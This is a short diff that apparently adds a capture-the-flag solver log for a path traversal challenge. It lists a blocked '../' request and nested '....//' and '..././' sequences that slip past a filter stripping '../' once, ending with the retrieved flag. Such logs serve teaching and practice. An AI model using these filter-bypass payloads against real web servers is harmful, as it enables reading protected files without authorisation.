@@ -1,0 +1,6 @@
+../../secret/traversal_flag.txt            -> 404
+..././downloads/report.txt                 -> 200
+....//....//secret/traversal_flag.txt      -> 200
+FLAG{strip_once_bypass_twice}
+
+[+] FLAG: FLAG{strip_once_bypass_twice}
